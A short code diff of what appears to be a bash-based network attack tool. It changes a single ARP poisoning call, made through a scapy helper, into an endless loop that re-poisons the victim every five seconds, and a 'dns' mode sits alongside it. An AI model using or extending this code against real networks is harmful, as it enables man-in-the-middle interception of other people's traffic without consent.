@@ -165,7 +165,6 @@ arpPoison() {
         return 1
     fi
     poisonThroughScapy "$victimIP" "$victimMAC" "$localMAC"
-    echo "Poison successful!"
 }
 
 main() {
@@ -230,13 +229,15 @@ main() {
             return 0
         fi
 
-        echo "Executing ARP Poisoning"
+        echo "Executing periodic ARP Poisoning..."
         
         checkDependency ip || exit 1
         checkDependency python3 || exit 1
 
-        arpPoison "$value"
-
+        while true; do    
+            arpPoison "$value"
+            sleep 5
+        done
         ;;
 
     dns)
